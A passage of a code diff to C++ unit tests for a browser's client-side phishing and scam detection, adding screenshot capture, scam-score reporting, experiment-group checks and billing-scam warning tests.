   EXPECT_CALL(*csd_service_, AtPhishingReportLimit()).Times(0);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
@@ -3930,10 +4901,18 @@ TEST_F(ClientSideDetectionHostDebugFeaturesTest,
 class ClientSideDetectionHostScamDetectionTest
     : public ClientSideDetectionHostTest {
  public:
-  ClientSideDetectionHostScamDetectionTest() = default;
+  ClientSideDetectionHostScamDetectionTest()
+      : ClientSideDetectionHostTest(
+            base::test::TaskEnvironment::TimeSource::MOCK_TIME) {}
 
   void SetUp() override {
     ClientSideDetectionHostTest::SetUp();
+    if (!csd_host_) {
+      return;
+    }
+    auto capturer = std::make_unique<FakeVisualCapturer>();
+    capturer_ = capturer.get();
+    csd_host_->SetVisualCapturerForTesting(std::move(capturer));
     SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
     database_manager_->SetAllowlistLookupDetailsForUrl(example_url_, false);
 
@@ -3946,6 +4925,11 @@ class ClientSideDetectionHostScamDetectionTest
     ON_CALL(*intelligent_scan_delegate_, GetIntelligentScanModelType(_))
         .WillByDefault(Return(IntelligentScanDelegate::ModelType::kOnDevice));
     NavigateAndCommit(example_url_);
+  }
+
+  void TearDown() override {
+    capturer_ = nullptr;
+    ClientSideDetectionHostTest::TearDown();
   }
 
   void CacheForcedTriggerInfo(bool has_llama_forced_trigger_info,
@@ -4011,10 +4995,20 @@ class ClientSideDetectionHostScamDetectionTest
   }
 
   void SetIntelligentScanCallback(bool should_return_response) {
-    EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _))
+    SetIntelligentScanCallback(should_return_response, example_scam_score_);
+  }
+
+  void SetIntelligentScanCallback(bool should_return_response,
+                                  std::optional<float> returned_scam_score,
+                                  testing::Matcher<std::optional<std::string>>
+                                      expected_tab_screenshot = _) {
+    EXPECT_CALL(*intelligent_scan_delegate_,
+                StartIntelligentScan(_, example_url_.spec(),
+                                     expected_tab_screenshot, _))
         .WillOnce(
             [=, this](
-                std::string rendered_text,
+                std::string rendered_text, std::string url,
+                std::optional<std::string> tab_screenshot,
                 IntelligentScanDelegate::IntelligentScanDoneCallback callback) {
               base::UnguessableToken token = base::UnguessableToken::Create();
               IntelligentScanDelegate::IntelligentScanResult
@@ -4033,6 +5027,7 @@ class ClientSideDetectionHostScamDetectionTest
               scam_detection_response.model_version = example_model_version_;
               scam_detection_response.brand = example_brand_;
               scam_detection_response.intent = example_intent_;
+              scam_detection_response.scam_score = returned_scam_score;
               std::move(callback).Run(scam_detection_response);
               return token;
             });
@@ -4044,6 +5039,20 @@ class ClientSideDetectionHostScamDetectionTest
       std::optional<std::string> expected_llama_forced_trigger_info_trigger_url,
       bool returned_is_phishing,
       IntelligentScanVerdict returned_intelligent_scan_verdict) {
+    SetSendClientReportPhishingRequestCallback(
+        has_expected_brand_and_intent, expected_no_info_reason,
+        expected_llama_forced_trigger_info_trigger_url, returned_is_phishing,
+        returned_intelligent_scan_verdict,
+        has_expected_brand_and_intent ? example_scam_score_ : std::nullopt);
+  }
+
+  void SetSendClientReportPhishingRequestCallback(
+      bool has_expected_brand_and_intent,
+      std::optional<IntelligentScanInfo::NoInfoReason> expected_no_info_reason,
+      std::optional<std::string> expected_llama_forced_trigger_info_trigger_url,
+      bool returned_is_phishing,
+      IntelligentScanVerdict returned_intelligent_scan_verdict,
+      std::optional<float> expected_scam_score) {
     EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _))
         .Times(1)
         .WillOnce([=, this](std::unique_ptr<ClientPhishingRequest> request,
@@ -4075,6 +5084,53 @@ class ClientSideDetectionHostScamDetectionTest
             EXPECT_FALSE(
                 request->llama_forced_trigger_info().has_trigger_url());
           }
+          if (expected_scam_score.has_value()) {
+            EXPECT_EQ(request->intelligent_scan_info().scam_score(),
+                      expected_scam_score.value());
+          } else {
+            EXPECT_FALSE(request->intelligent_scan_info().has_scam_score());
+          }
+          EXPECT_THAT(
+              request->population().finch_active_groups(),
+              testing::Contains(
+                  base::FeatureList::IsEnabled(
+                      kClientSideDetectionScamDetectionRequestWithUrl)
+                      ? "ClientSideDetectionScamDetectionRequestWithUrl.Enabled"
+                      : "ClientSideDetectionScamDetectionRequestWithUrl."
+                        "Control"));
+          if (request->client_side_detection_type() ==
+              ClientSideDetectionType::FORCE_REQUEST) {
+            EXPECT_THAT(
+                request->population().finch_active_groups(),
+                testing::Contains(
+                    base::FeatureList::IsEnabled(
+                        kClientSideDetectionSecondForceRequestWithDelay)
+                        ? "ClientSideDetectionSecondForceRequestWithDelay"
+                          ".Enabled." +
+                              base::NumberToString(
+                                  kCsdForceRequestDelayMs.Get())
+                        : "ClientSideDetectionSecondForceRequestWithDelay"
+                          ".Control"));
+          } else {
+            EXPECT_THAT(
+                request->population().finch_active_groups(),
+                testing::Not(testing::Contains(
+                    base::FeatureList::IsEnabled(
+                        kClientSideDetectionSecondForceRequestWithDelay)
+                        ? "ClientSideDetectionSecondForceRequestWithDelay"
+                          ".Enabled." +
+                              base::NumberToString(
+                                  kCsdForceRequestDelayMs.Get())
+                        : "ClientSideDetectionSecondForceRequestWithDelay"
+                          ".Control")));
+          }
+          EXPECT_THAT(
+              request->population().finch_active_groups(),
+              testing::Contains(
+                  base::FeatureList::IsEnabled(
+                      kClientSideDetectionServerModelMultimodal)
+                      ? "ClientSideDetectionServerModelMultimodal.Enabled"
+                      : "ClientSideDetectionServerModelMultimodal.Control"));
           std::move(callback).Run(example_url_, returned_is_phishing,
                                   net::HTTP_OK,
                                   returned_intelligent_scan_verdict);
@@ -4097,14 +5153,7 @@ class ClientSideDetectionHostScamDetectionTest
         expected_request_type, 1);
     if (is_intelligent_scan_available) {
       histogram_tester_.ExpectUniqueSample(
-          "SBClientPhishing.IsOnDeviceModelAvailableAtInquiryTime",
-          is_intelligent_scan_available.value(), 1);
-      histogram_tester_.ExpectUniqueSample(
           "SBClientPhishing.IsIntelligentScanAvailableAtInquiryTime",
-          is_intelligent_scan_available.value(), 1);
-      histogram_tester_.ExpectUniqueSample(
-          "SBClientPhishing.IsOnDeviceModelAvailableAtInquiryTime." +
-              GetRequestTypeName(expected_request_type),
           is_intelligent_scan_available.value(), 1);
       histogram_tester_.ExpectUniqueSample(
           "SBClientPhishing.IsIntelligentScanAvailableAtInquiryTime." +
@@ -4112,13 +5161,7 @@ class ClientSideDetectionHostScamDetectionTest
           is_intelligent_scan_available.value(), 1);
     } else {
       histogram_tester_.ExpectTotalCount(
-          "SBClientPhishing.IsOnDeviceModelAvailableAtInquiryTime", 0);
-      histogram_tester_.ExpectTotalCount(
           "SBClientPhishing.IsIntelligentScanAvailableAtInquiryTime", 0);
-      histogram_tester_.ExpectTotalCount(
-          "SBClientPhishing.IsOnDeviceModelAvailableAtInquiryTime." +
-              GetRequestTypeName(expected_request_type),
-          0);
       histogram_tester_.ExpectTotalCount(
           "SBClientPhishing.IsIntelligentScanAvailableAtInquiryTime." +
               GetRequestTypeName(expected_request_type),
@@ -4126,15 +5169,10 @@ class ClientSideDetectionHostScamDetectionTest
     }
     if (model_has_successful_response.has_value()) {
       histogram_tester_.ExpectUniqueSample(
-          "SBClientPhishing.OnDeviceModelHasSuccessfulResponse",
-          model_has_successful_response.value(), 1);
-      histogram_tester_.ExpectUniqueSample(
           "SBClientPhishing.IntelligentScanHasSuccessfulResponse." +
               GetRequestTypeName(expected_request_type),
           model_has_successful_response.value(), 1);
     } else {
-      histogram_tester_.ExpectTotalCount(
-          "SBClientPhishing.OnDeviceModelHasSuccessfulResponse", 0);
       histogram_tester_.ExpectTotalCount(
           "SBClientPhishing.IntelligentScanHasSuccessfulResponse." +
               GetRequestTypeName(expected_request_type),
@@ -4144,9 +5182,17 @@ class ClientSideDetectionHostScamDetectionTest
       histogram_tester_.ExpectUniqueSample(
           "SBClientPhishing.IntelligentScanVerdict",
           intelligent_scan_verdict.value(), 1);
+      histogram_tester_.ExpectUniqueSample(
+          "SBClientPhishing.IntelligentScanVerdict." +
+              GetRequestTypeName(expected_request_type),
+          intelligent_scan_verdict.value(), 1);
     } else {
       histogram_tester_.ExpectTotalCount(
           "SBClientPhishing.IntelligentScanVerdict", 0);
+      histogram_tester_.ExpectTotalCount(
+          "SBClientPhishing.IntelligentScanVerdict." +
+              GetRequestTypeName(expected_request_type),
+          0);
     }
   }
 
@@ -4186,33 +5232,46 @@ class ClientSideDetectionHostScamDetectionTest
     verdict.set_url(example_url_.spec());
     verdict.set_client_score(client_score);
     verdict.set_is_phishing(is_phishing);
-    csd_host_->PhishingDetectionDone(
-        type,
-        /*is_sample_ping=*/false, did_match_high_confidence_allowlist,
-        clock_.NowTicks(), mojom::PhishingDetectorResult::SUCCESS,
-        mojo_base::ProtoWrapper(verdict));
+    csd_host_->PhishingDetectionDone(type,
+                                     /*is_sample_ping=*/false,
+                                     did_match_high_confidence_allowlist,
+                                     /*is_invalid_ip=*/false, clock_.NowTicks(),
+                                     mojom::PhishingDetectorResult::SUCCESS,
+                                     mojo_base::ProtoWrapper(verdict));
+  }
+
+  void OnScreenshotTaken(
+      std::unique_ptr<ClientPhishingRequest> verdict,
+      std::optional<bool> did_match_high_confidence_allowlist,
+      bool is_invalid_ip,
+      std::string inner_text,
+      const content::CopyFromSurfaceResult& result,
+      std::optional<base::TimeTicks> capture_start_time = std::nullopt) {
+    csd_host_->OnScreenshotTaken(
+        std::move(verdict), did_match_high_confidence_allowlist, is_invalid_ip,
+        std::move(inner_text), capture_start_time.value_or(clock_.NowTicks()),
+        result);
   }
 
   void SetExampleUrl(GURL example_url) { example_url_ = example_url; }
 
+  raw_ptr<FakeVisualCapturer> capturer_ = nullptr;
   base::HistogramTester histogram_tester_;
   GURL example_url_{"http://suspiciousurl.com/"};
   std::string example_brand_ = "Example Brand";
   std::string example_intent_ = "Example Intent";
+  std::optional<float> example_scam_score_ = 0.85f;
   int example_model_version_ = 123;
 };
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        IntelligentScanDisabledByDelegate) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   EXPECT_CALL(*intelligent_scan_delegate_, ShouldRequestIntelligentScan(_))
       .WillOnce(Return(false));
   // Because the delegate has disabled intelligent scan, we will
   // NOT start the intelligent scan.
-  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _)).Times(0);
+  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _, _, _))
+      .Times(0);
   EXPECT_CALL(*intelligent_scan_delegate_, OnScamWarningShown()).Times(0);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/false,
@@ -4239,10 +5298,6 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        IntelligentScanWithEmptyResponse) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetIntelligentScanCallback(/*should_return_response=*/false);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/false,
@@ -4269,10 +5324,6 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        IntelligentScanWithFullResponse) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetIntelligentScanCallback(/*should_return_response=*/true);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/true,
@@ -4296,18 +5347,21 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
       /*model_has_successful_response=*/true,
       /*intelligent_scan_verdict=*/
       IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.Multimodal.ScreenshotCaptureStatus", 0);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.Multimodal.ScreenshotCaptureLatency", 0);
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.Multimodal.ScreenshotCaptureSize", 0);
   EXPECT_TRUE(Mock::VerifyAndClear(intelligent_scan_delegate_.get()));
 }
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        EmptyInnerTextDoesNotTriggersIntelligentScan) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   raw_delegate_->ForceEmptyInnerText();
   // Because the inner text is empty, we will NOT start the intelligent scan.
-  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _)).Times(0);
+  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _, _, _))
+      .Times(0);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/false,
       /*expected_no_info_reason=*/IntelligentScanInfo::EMPTY_TEXT,
@@ -4332,16 +5386,13 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        ShortInnerTextDoesNotTriggersIntelligentScan) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // The current inner text is too short. Threshold is set at
   // ClientSideDetectionHost::kInnerTextMinThresholdBytes.
   raw_delegate_->SetInnerText("text");
   // Because the inner text is too short, we will NOT start the intelligent
   // scan.
-  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _)).Times(0);
+  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _, _, _))
+      .Times(0);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/false,
       /*expected_no_info_reason=*/IntelligentScanInfo::TEXT_TOO_SHORT,
@@ -4366,13 +5417,10 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        AllowlistedOnHCDoesNotTriggersIntelligentScan) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // Because the URL is on the HC allowlist, we will NOT start the intelligent
   // scan.
-  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _)).Times(0);
+  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _, _, _))
+      .Times(0);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/false,
       /*expected_no_info_reason=*/IntelligentScanInfo::ALLOWLISTED,
@@ -4399,16 +5447,13 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        NoIntelligentScanDoesNotTriggersIntelligentScan) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   EXPECT_CALL(*intelligent_scan_delegate_, GetIntelligentScanModelType(_))
       .WillOnce(
           Return(IntelligentScanDelegate::ModelType::kNotSupportedOnDevice));
   // Because the intelligent scan is unavailable, we will NOT start the
   // intelligent scan.
-  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _)).Times(0);
+  EXPECT_CALL(*intelligent_scan_delegate_, StartIntelligentScan(_, _, _, _))
+      .Times(0);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/false,
       /*expected_no_info_reason=*/
@@ -4434,10 +5479,6 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        ScamExperimentVerdictOnClientPhishingResponseAndShowBlockingPage) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetIntelligentScanCallback(/*should_return_response=*/true);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/true,
@@ -4480,13 +5521,7 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        RTLookupResponseLlamaForcedTriggerInfoTriggersIntelligentScan) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo,
-               kClientSideDetectionLlamaForcedTriggerInfoForScamDetection},
-              {});
+  SetFeatures({}, {});
   CacheForcedTriggerInfo(
       /*has_llama_forced_trigger_info=*/true,
       /*intelligent_scan=*/true,
@@ -4528,13 +5563,7 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 TEST_F(
     ClientSideDetectionHostScamDetectionTest,
     RedirectChainContainsRTLookupResponseLlamaForcedTriggerInfoSoItTriggersIntelligentScan) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo,
-               kClientSideDetectionLlamaForcedTriggerInfoForScamDetection},
-              {});
+  SetFeatures({}, {});
 
   GURL first_url_redirect("http://firsturlsuspicious.com/");
   GURL second_url_redirect("http://secondurlnotsuspicious.com/");
@@ -4564,13 +5593,13 @@ TEST_F(
                          /*intelligent_scan=*/true,
                          /*cache_expression=*/first_url_redirect.GetContent());
 
+  // Re-set the example URL to the final url in the redirect chain.
+  SetExampleUrl(third_url_redirect);
+
   EXPECT_CALL(*intelligent_scan_delegate_,
               ShouldRequestIntelligentScan(IntelligentScanEnabledVerdict()))
       .WillOnce(Return(true));
   SetIntelligentScanCallback(/*should_return_response=*/true);
-
-  // Re-set the example URL to the final url in the redirect chain.
-  SetExampleUrl(third_url_redirect);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/true,
       /*expected_no_info_reason=*/std::nullopt,
@@ -4602,13 +5631,7 @@ TEST_F(
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        RedirectChainDoesNotContainRTLookupResponseLlamaForcedTriggerInfo) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo,
-               kClientSideDetectionLlamaForcedTriggerInfoForScamDetection},
-              {});
+  SetFeatures({}, {});
 
   GURL first_url_redirect("http://firsturlnotsuspicious.com/");
   GURL second_url_redirect("http://secondurlnotsuspicious.com/");
@@ -4679,14 +5702,7 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 TEST_F(
     ClientSideDetectionHostScamDetectionTest,
     RedirectChainDoesContainRTLookupResponseLlamaForcedTriggerInfoButKillswitchIsEnabled) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionForcedLlamaRedirectChainKillswitch,
-               kClientSideDetectionSendLlamaForcedTriggerInfo,
-               kClientSideDetectionLlamaForcedTriggerInfoForScamDetection},
-              {});
+  SetFeatures({kClientSideDetectionForcedLlamaRedirectChainKillswitch}, {});
 
   GURL first_url_redirect("http://firsturlnotsuspicious.com/");
   GURL second_url_redirect("http://secondurlnotsuspicious.com/");
@@ -4760,14 +5776,7 @@ TEST_F(
 TEST_F(
     ClientSideDetectionHostScamDetectionTest,
     RTLookupResponseLlamaForcedTriggerInfoTriggersIntelligentScanAndShowWarning) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo,
-               kClientSideDetectionLlamaForcedTriggerInfoForScamDetection,
-               kClientSideDetectionShowLlamaScamVerdictWarning},
-              {});
+  SetFeatures({}, {});
   CacheForcedTriggerInfo(
       /*has_llama_forced_trigger_info=*/true,
       /*intelligent_scan=*/true,
@@ -4789,9 +5798,7 @@ TEST_F(
   UnsafeResource resource;
   resource.threat_subtype = ThreatSubtype::SCAM_EXPERIMENT_VERDICT_2;
   // We do expect the blocking page to pop up on a non-phishy response with the
-  // scam experiment verdict because
-  // kClientSideDetectionShowLlamaScamVerdictWarning is now enabled despite the
-  // is_phishy field is false.
+  // scam experiment verdict.
   EXPECT_CALL(*ui_manager_.get(),
               DisplayBlockingPage(HasScamThreatSubtype(resource)))
       .Times(1);
@@ -4818,14 +5825,7 @@ TEST_F(
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        CatchAllScamExperimentVerdictDoesNotShowWarning) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo,
-               kClientSideDetectionLlamaForcedTriggerInfoForScamDetection,
-               kClientSideDetectionShowLlamaScamVerdictWarning},
-              {});
+  SetFeatures({}, {});
 
   SetIntelligentScanCallback(/*should_return_response=*/true);
   SetSendClientReportPhishingRequestCallback(
@@ -4864,14 +5864,7 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
 
 TEST_F(ClientSideDetectionHostScamDetectionTest,
        CatchAllEnforcementScamExperimentVerdictDoesShowWarning) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo,
-               kClientSideDetectionLlamaForcedTriggerInfoForScamDetection,
-               kClientSideDetectionShowLlamaScamVerdictWarning},
-              {});
+  SetFeatures({}, {});
   SetIntelligentScanCallback(/*should_return_response=*/true);
   SetSendClientReportPhishingRequestCallback(
       /*has_expected_brand_and_intent=*/true,
@@ -4909,135 +5902,1553 @@ TEST_F(ClientSideDetectionHostScamDetectionTest,
       IntelligentScanVerdict::SCAM_EXPERIMENT_CATCH_ALL_ENFORCEMENT);
 }
 
-// Unit tests for ExtractClipboardData
-class ClientSideDetectionHostClipboardDataTest
-    : public ClientSideDetectionHostTest {
+TEST_F(ClientSideDetectionHostScamDetectionTest,
+       BillingScamExperimentVerdictShowsBillingWarning) {
+  SetFeatures({}, {});
+  SetIntelligentScanCallback(/*should_return_response=*/true);
+  SetSendClientReportPhishingRequestCallback(
+      /*has_expected_brand_and_intent=*/true,
+      /*expected_no_info_reason=*/std::nullopt,
+      /*expected_llama_forced_trigger_info_trigger_url=*/std::nullopt,
+      /*returned_is_phishing=*/false,
+      /*returned_intelligent_scan_verdict=*/
+      IntelligentScanVerdict::SCAM_EXPERIMENT_VERDICT_BILLING);
+  EXPECT_CALL(*intelligent_scan_delegate_,
+              ShouldShowScamWarning(std::optional<IntelligentScanVerdict>(
+                  IntelligentScanVerdict::SCAM_EXPERIMENT_VERDICT_BILLING)))
+      .WillOnce(Return(true));
+
+  UnsafeResource resource;
+  resource.threat_type = SBThreatType::SB_THREAT_TYPE_BILLING;
+  resource.threat_subtype = ThreatSubtype::SCAM_EXPERIMENT_VERDICT_BILLING;
+  // Because the callback responds with the billing verdict, we show the
+  // billing warning.
+  EXPECT_CALL(*ui_manager_.get(),
+              DisplayBlockingPage(HasThreatTypeAndSubtype(resource)))
+      .Times(1);
+
+  PhishingDetectionDone(/*is_phishing=*/false, /*client_score=*/0.8f,
+                        ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED,
+                        /*did_match_high_confidence_allowlist=*/false);
+
+  VerifyExpectedCalls();
+  VerifyGeneralScamDetectionHistograms(
+      /*expected_request_type=*/ClientSideDetectionType::
+          KEYBOARD_LOCK_REQUESTED,
+      /*is_intelligent_scan_available=*/true,
+      /*model_has_successful_response=*/true,
+      /*intelligent_scan_verdict=*/
+      IntelligentScanVerdict::SCAM_EXPERIMENT_VERDICT_BILLING);
+}
+
+TEST_F(ClientSideDetectionHostScamDetectionTest,
+       BillingScamExperimentVerdictWithPhishingShowsPhishingWarning) {
+  SetFeatures({}, {});
+  SetIntelligentScanCallback(/*should_return_response=*/true);
+  SetSendClientReportPhishingRequestCallback(
+      /*has_expected_brand_and_intent=*/true,
+      /*expected_no_info_reason=*/std::nullopt,
+      /*expected_llama_forced_trigger_info_trigger_url=*/std::nullopt,
+      /*returned_is_phishing=*/true,
+      /*returned_intelligent_scan_verdict=*/
+      IntelligentScanVerdict::SCAM_EXPERIMENT_VERDICT_BILLING);
+  EXPECT_CALL(*intelligent_scan_delegate_,
+              ShouldShowScamWarning(std::optional<IntelligentScanVerdict>(
+                  IntelligentScanVerdict::SCAM_EXPERIMENT_VERDICT_BILLING)))
+      .WillOnce(Return(true));
+
+  UnsafeResource resource;
+  resource.threat_type = SBThreatType::SB_THREAT_TYPE_URL_CLIENT_SIDE_PHISHING;
+  resource.threat_subtype = ThreatSubtype::SCAM_EXPERIMENT_VERDICT_BILLING;
+  // The phishing warning takes precedence over the billing warning, but the
+  // billing subtype is kept for metrics.
+  EXPECT_CALL(*ui_manager_.get(),
+              DisplayBlockingPage(HasThreatTypeAndSubtype(resource)))
+      .Times(1);
+
+  PhishingDetectionDone(/*is_phishing=*/false, /*client_score=*/0.8f,
+                        ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED,
+                        /*did_match_high_confidence_allowlist=*/false);
+
+  VerifyExpectedCalls();
+}
+
+TEST_F(ClientSideDetectionHostScamDetectionTest,
+       ScamScoreNotPopulatedWhenFeatureDisabled) {
+  SetFeatures({}, {kClientSideDetectionScamScore});
+  SetIntelligentScanCallback(/*should_return_response=*/true);
+  SetSendClientReportPhishingRequestCallback(
+      /*has_expected_brand_and_intent=*/true,
+      /*expected_no_info_reason=*/std::nullopt,
+      /*expected_llama_forced_trigger_info_trigger_url=*/std::nullopt,
+      /*returned_is_phishing=*/false,
+      /*returned_intelligent_scan_verdict=*/
+      IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE,
+      /*expected_scam_score=*/std::nullopt);
+  EXPECT_CALL(*intelligent_scan_delegate_,
+              ShouldShowScamWarning(std::optional<IntelligentScanVerdict>(
+                  IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE)))
+      .WillOnce(Return(false));
+
+  PhishingDetectionDone(/*is_phishing=*/false, /*client_score=*/0.8f,
+                        ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED,
+                        /*did_match_high_confidence_allowlist=*/false);
+
+  VerifyExpectedCalls();
+  VerifyGeneralScamDetectionHistograms(
+      /*expected_request_type=*/ClientSideDetectionType::
+          KEYBOARD_LOCK_REQUESTED,
+      /*is_intelligent_scan_available=*/true,
+      /*model_has_successful_response=*/true,
+      /*intelligent_scan_verdict=*/
+      IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
+}
+
+TEST_F(ClientSideDetectionHostScamDetectionTest,
+       ScamScorePopulatedWhenFeatureEnabled) {
+  SetFeatures({kClientSideDetectionScamScore,
+               kClientSideDetectionScamDetectionRequestWithUrl},
+              {});
+  SetIntelligentScanCallback(/*should_return_response=*/true);
+  SetSendClientReportPhishingRequestCallback(
+      /*has_expected_brand_and_intent=*/true,
+      /*expected_no_info_reason=*/std::nullopt,
+      /*expected_llama_forced_trigger_info_trigger_url=*/std::nullopt,
+      /*returned_is_phishing=*/false,
+      /*returned_intelligent_scan_verdict=*/
+      IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE,
+      /*expected_scam_score=*/example_scam_score_);
+  EXPECT_CALL(*intelligent_scan_delegate_,
+              ShouldShowScamWarning(std::optional<IntelligentScanVerdict>(
+                  IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE)))
+      .WillOnce(Return(false));
+
+  PhishingDetectionDone(/*is_phishing=*/false, /*client_score=*/0.8f,
+                        ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED,
+                        /*did_match_high_confidence_allowlist=*/false);
+
+  VerifyExpectedCalls();
+  VerifyGeneralScamDetectionHistograms(
+      /*expected_request_type=*/ClientSideDetectionType::
+          KEYBOARD_LOCK_REQUESTED,
+      /*is_intelligent_scan_available=*/true,
+      /*model_has_successful_response=*/true,
+      /*intelligent_scan_verdict=*/
+      IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
+}
+
+TEST_F(ClientSideDetectionHostScamDetectionTest,
+       ScamScoreNotPopulatedWhenModelOmitsScore) {
+  SetFeatures({kClientSideDetectionScamScore}, {});
+  SetIntelligentScanCallback(/*should_return_response=*/true,
+                             /*returned_scam_score=*/std::nullopt);
+  SetSendClientReportPhishingRequestCallback(
+      /*has_expected_brand_and_intent=*/true,
+      /*expected_no_info_reason=*/std::nullopt,
+      /*expected_llama_forced_trigger_info_trigger_url=*/std::nullopt,
+      /*returned_is_phishing=*/false,
+      /*returned_intelligent_scan_verdict=*/
+      IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE,
+      /*expected_scam_score=*/std::nullopt);
+  EXPECT_CALL(*intelligent_scan_delegate_,
+              ShouldShowScamWarning(std::optional<IntelligentScanVerdict>(
+                  IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE)))
+      .WillOnce(Return(false));
+
+  PhishingDetectionDone(/*is_phishing=*/false, /*client_score=*/0.8f,
+                        ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED,
+                        /*did_match_high_confidence_allowlist=*/false);
+
+  VerifyExpectedCalls();
+  VerifyGeneralScamDetectionHistograms(
+      /*expected_request_type=*/ClientSideDetectionType::
+          KEYBOARD_LOCK_REQUESTED,
+      /*is_intelligent_scan_available=*/true,
+      /*model_has_successful_response=*/true,
+      /*intelligent_scan_verdict=*/
+      IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
+}
+
+TEST_F(ClientSideDetectionHostScamDetectionTest,
+       MultimodalScreenshotCapturedAndEncodedToPng) {
+  SetFeatures({kClientSideDetectionServerModelMultimodal}, {});
+  SetIntelligentScanCallback(/*should_return_response=*/true);
